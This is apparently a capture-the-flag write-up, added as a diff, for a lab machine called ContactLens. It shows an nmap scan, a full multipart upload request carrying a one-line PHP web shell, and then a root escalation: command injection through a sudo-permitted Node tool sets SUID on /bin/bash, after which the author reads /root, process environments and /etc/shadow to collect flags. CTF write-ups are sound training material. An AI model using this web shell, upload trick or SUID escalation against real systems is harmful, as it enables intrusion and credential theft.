@@ -1,0 +1,290 @@
+CONTACTLENS FLAG(other, 2:system, env, root)
+
+# First I scan the ip
+$ curl http://10.0.1.2
+curl: (7) Failed to connect to 10.0.1.2:80 after 340 ms: Could not connect to server
+[darkglitch@archlinux ~]$ sudo nmap -sS -Pn -p- -T4 10.0.1.2
+[sudo] password for darkglitch: 
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-14 07:21 +0800
+Nmap scan report for 10.0.1.2
+Host is up (0.34s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+1337/tcp open  waste
+
+-Then I found a 2 port for shell and a web
+
+# Ill inspect the web and try to add a data like image and some example data;
+then after that I try to update and upload a php script and it's successfull and it returns a remote command execution
+POST /endpoint/update.php HTTP/1.1
+Host: 10.0.1.2:1337
+Content-Length: 785
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundarydt1zQMxLHI8CUJok
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36
+Origin: http://10.0.1.2:1337
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://10.0.1.2:1337/
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Connection: keep-alive
+
+------WebKitFormBoundarydt1zQMxLHI8CUJok
+Content-Disposition: form-data; name="tbl_contact_id"
+
+12
+------WebKitFormBoundarydt1zQMxLHI8CUJok
+Content-Disposition: form-data; name="contact_image"; filename="white_logo.php"
+Content-Type: application/x-php
+
+<?php passthru($_GET['cmd']);?>
+
+------WebKitFormBoundarydt1zQMxLHI8CUJok
+Content-Disposition: form-data; name="contact_name"
+
+Admin Admins
+------WebKitFormBoundarydt1zQMxLHI8CUJok
+Content-Disposition: form-data; name="contact_number"
+
+09123456789
+------WebKitFormBoundarydt1zQMxLHI8CUJok
+Content-Disposition: form-data; name="contact_email"
+
+admin@gmail.com
+------WebKitFormBoundarydt1zQMxLHI8CUJok
+Content-Disposition: form-data; name="contact_address"
+
+maona
+------WebKitFormBoundarydt1zQMxLHI8CUJok--
+
+-Then the file located is in the images/white_logo.php
+
+
+# After that I searched it in the browser
+http://10.0.1.2/images/white_logo.php?cmd=ls
+
+-And in this part it returns an output and I trigger the nc
+
+
+# I found a flag here in the ETSCTF.html:
+www-data@contactlens:~/html/images$ ls
+ls
+birddddddddddd.jpg  white_logo.php
+www-data@contactlens:~/html/images$ pwd
+pwd
+/var/www/html/images
+www-data@contactlens:~/html/images$ cd ..
+cd ..
+www-data@contactlens:~/html$ ls
+ls
+ETSCTF.html  contact_manager_db.sql  images		      index.php
+conn	     endpoint		     index.nginx-debian.html
+www-data@contactlens:~/html$ cat ETSCTF.html
+cat ETSCTF.html
+<html><title>ETSCTF_3a6e902223e102b3da1e2e39a154dd19</title><body></body>
+www-data@contactlens:~/html$
+
+
+I try sudo -l but look what I found a new discovery for bypassing the root; I thought it was ssh but that's only
+a noise:
+www-data@contactlens:/home/ETSCTF$ sudo -l
+Matching Defaults entries for www-data on contactlens:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+
+User www-data may run the following commands on contactlens:
+    (ALL : ALL) NOPASSWD: /usr/local/bin/contactlens
+www-data@contactlens:/home/ETSCTF$ sudo /usr/local/bin/contactlens
+You need three parameters URL,OpenSSL & includeSpdy
+
+- it needed a 3 parameters so I gave this command
+
+
+This is how I root this look like I know it's something messy but you can adjust it:
+www-data@contactlens:/home/ETSCTF$ sudo -l
+Matching Defaults entries for www-data on contactlens:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+
+User www-data may run the following commands on contactlens:
+    (ALL : ALL) NOPASSWD: /usr/local/bin/contactlens
+www-data@contactlens:/home/ETSCTF$ sudo /usr/local/bin/contactlens
+You need three parameters URL,OpenSSL & includeSpdy
+www-data@contactlens:/home/ETSCTF$ sudo /usr/local/bin/contactlens "http://127.0.0.1" "ls -la /root" "try"
+Promise { <pending> }
+(node:512) UnhandledPromiseRejectionWarning: Error: Command failed: ls -la /root version
+ls: cannot access 'version': No such file or directory
+
+    at ChildProcess.exithandler (child_process.js:308:12)
+    at ChildProcess.emit (events.js:314:20)
+    at maybeClose (internal/child_process.js:1022:16)
+    at Socket.<anonymous> (internal/child_process.js:444:11)
+    at Socket.emit (events.js:314:20)
+    at Pipe.<anonymous> (net.js:676:12)
+(node:512) UnhandledPromiseRejectionWarning: Unhandled promise rejection. This error originated either by throwing inside of an async function without a catch block, or by rejecting a promise which was not handled with .catch(). To terminate the node process on unhandled promise rejection, use the CLI flag `--unhandled-rejections=strict` (see https://nodejs.org/api/cli.html#cli_unhandled_rejections_mode). (rejection id: 1)
+(node:512) [DEP0018] DeprecationWarning: Unhandled promise rejections are deprecated. In the future, promise rejections that are not handled will terminate the Node.js process with a non-zero exit code.
+www-data@contactlens:/home/ETSCTF$ ls -la
+total 24
+drwxr-xr-x 3 ETSCTF nogroup 4096 Oct 24  2023 .
+drwxr-xr-x 1 root   root    4096 Oct 24  2023 ..
+-rw-r--r-- 1 ETSCTF nogroup  220 Mar 27  2022 .bash_logout
+-rw-r--r-- 1 ETSCTF nogroup 3526 Mar 27  2022 .bashrc
+-rw-r--r-- 1 ETSCTF nogroup  807 Mar 27  2022 .profile
+drwxr-xr-x 2 ETSCTF nogroup 4096 Apr 19  2023 .ssh
+www-data@contactlens:/home/ETSCTF$ cd /usr/loca/lib/node_modules/ish2/bin
+bash: cd: /usr/loca/lib/node_modules/ish2/bin: No such file or directory
+www-data@contactlens:/home/ETSCTF$ cd /usr/local/lib/node_modules/ush2/bin
+bash: cd: /usr/local/lib/node_modules/ush2/bin: No such file or directory
+www-data@contactlens:/home/ETSCTF$ cd /usr/local/lib/node_modules/ish2/bin
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ ls
+index.js
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ ls -la
+total 12
+drwxrwxr-x 2 root root 4096 Sep 13  2023 .
+drwxr-xr-x 4 root root 4096 Oct 24  2023 ..
+-rwxr-xr-x 1 root root  254 Sep 13  2023 index.js
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ sudo /usr/local/bin/contactlens "http://127.0.0.1" "touch test.txt" "try"                                      
+Promise { <pending> }
+/opt/ish2/node_modules/semver/semver.js:344
+    throw new TypeError('Invalid Version: ' + version)
+    ^
+
+TypeError: Invalid Version: undefined
+    at new SemVer (/opt/ish2/node_modules/semver/semver.js:344:11)
+    at compare (/opt/ish2/node_modules/semver/semver.js:653:10)
+    at Function.lt (/opt/ish2/node_modules/semver/semver.js:687:10)
+    at /opt/ish2/node_modules/is-http2/index.js:38:19
+    at ChildProcess.exithandler (child_process.js:299:7)
+    at ChildProcess.emit (events.js:314:20)
+    at maybeClose (internal/child_process.js:1022:16)
+    at Socket.<anonymous> (internal/child_process.js:444:11)
+    at Socket.emit (events.js:314:20)
+    at Pipe.<anonymous> (net.js:676:12)
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ ls -la
+total 16
+drwxrwxr-x 1 root root 4096 Dec 14 01:45 .
+drwxr-xr-x 1 root root 4096 Oct 24  2023 ..
+-rwxr-xr-x 1 root root  254 Sep 13  2023 index.js
+-rw-r--r-- 1 root root    0 Dec 14 01:45 test.txt
+-rw-r--r-- 1 root root    0 Dec 14 01:45 version
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ cat test.txt
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ cat version
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ /bin/bash -p
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ sudo /usr/local/bin/contact/lens "http://127.0.0.1" "chmod +s /bin/bash" "try"                                                                 
+
+We trust you have received the usual lecture from the local System
+Administrator. It usually boils down to these three things:
+
+    #1) Respect the privacy of others.
+    #2) Think before you type.
+    #3) With great power comes great responsibility.
+
+[sudo] password for www-data: 
+
+
+Sorry, try again.
+[sudo] password for www-data: 
+
+
+Sorry, try again.
+[sudo] password for www-data: 
+
+
+
+sudo: 3 incorrect password attempts
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ sudo /usr/local/bin/contactlens "http://127.0.0.1" "chmod +s /bin/bash" "try"
+Promise { <pending> }
+/opt/ish2/node_modules/semver/semver.js:344
+    throw new TypeError('Invalid Version: ' + version)
+    ^
+
+TypeError: Invalid Version: undefined
+    at new SemVer (/opt/ish2/node_modules/semver/semver.js:344:11)
+    at compare (/opt/ish2/node_modules/semver/semver.js:653:10)
+    at Function.lt (/opt/ish2/node_modules/semver/semver.js:687:10)
+    at /opt/ish2/node_modules/is-http2/index.js:38:19
+    at ChildProcess.exithandler (child_process.js:299:7)
+    at ChildProcess.emit (events.js:314:20)
+    at maybeClose (internal/child_process.js:1022:16)
+    at Process.ChildProcess._handle.onexit (internal/child_process.js:287:5)
+www-data@contactlens:/usr/local/lib/node_modules/ish2/bin$ /bin/bash
+bash-5.1$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+bash-5.1$ ls -la /bin/bash
+-rwsr-sr-x 1 root root 1234376 Mar 27  2022 /bin/bash
+bash-5.1$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+bash-5.1$ ls -la /root
+ls: cannot open directory '/root': Permission denied
+bash-5.1$ /bin/bash -p
+bash-5.1# id
+uid=33(www-data) gid=33(www-data) euid=0(root) egid=0(root) groups=0(root),33(www-data)
+bash-5.1# ls -la /root
+total 16
+drwx------ 1 root root 4096 Oct 24  2023 .
+drwxr-xr-x 1 root root 4096 Dec 13 23:21 ..
+-rw-r--r-- 1 root root  571 Apr 10  2021 .bashrc
+-rw-r--r-- 1 root root  161 Jul  9  2019 .profile
+-rw-r--r-- 1 root root    0 Oct 24  2023 ETSCTF_4307b14aff2c9435667382d10cb5b381
+
+
+
+# And this is the remaining flags:
+bash-5.1# id
+uid=33(www-data) gid=33(www-data) euid=0(root) egid=0(root) groups=0(root),33(www-data)
+bash-5.1# ls -la /root
+total 16
+drwx------ 1 root root 4096 Oct 24  2023 .
+drwxr-xr-x 1 root root 4096 Dec 13 23:21 ..
+-rw-r--r-- 1 root root  571 Apr 10  2021 .bashrc
+-rw-r--r-- 1 root root  161 Jul  9  2019 .profile
+-rw-r--r-- 1 root root    0 Oct 24  2023 ETSCTF_4307b14aff2c9435667382d10cb5b381
+bash-5.1# env
+PWD=/usr/local/lib/node_modules/ish2/bin
+HOME=/var/www
+TERM=xterm
+USER=www-data
+SHLVL=5
+OLDPWD=/home/ETSCTF
+_=/usr/bin/env
+bash-5.1# cat /proc/7/environ
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/binHOSTNAME=contactlens.echocity-f.comTERM=xtermENVFLAG_HASH=d3697f899c62c05a68f2a9edaac6168f2c2a16f45841c6c8d6073633d53fd935ETSCTF_FLAG=ETSCTF_961ee8521d4e1bc47752073e3cf375d4DEBIAN_FRONTEND=noninteractiveTINI_VERSION=v0.19.0HOME=/rootbash-5.1# cat /etc/shadow
+root:*:19458:0:99999:7:::
+daemon:*:19458:0:99999:7:::
+bin:*:19458:0:99999:7:::
+sys:*:19458:0:99999:7:::
+sync:*:19458:0:99999:7:::
+games:*:19458:0:99999:7:::
+man:*:19458:0:99999:7:::
+lp:*:19458:0:99999:7:::
+mail:*:19458:0:99999:7:::
+news:*:19458:0:99999:7:::
+uucp:*:19458:0:99999:7:::
+proxy:*:19458:0:99999:7:::
+www-data:*:19458:0:99999:7:::
+backup:*:19458:0:99999:7:::
+list:*:19458:0:99999:7:::
+irc:*:19458:0:99999:7:::
+gnats:*:19458:0:99999:7:::
+nobody:*:19458:0:99999:7:::
+_apt:*:19458:0:99999:7:::
+mysql:!:19654:0:99999:7:::
+sshd:*:19654:0:99999:7:::
+ETSCTF:ETSCTF_ab09564bed755689399a6bc577ef23bf:19654:0:99999:7:::
+
+
+--DONE
+
+
+
+
+
+
+
+
+
+
+
+
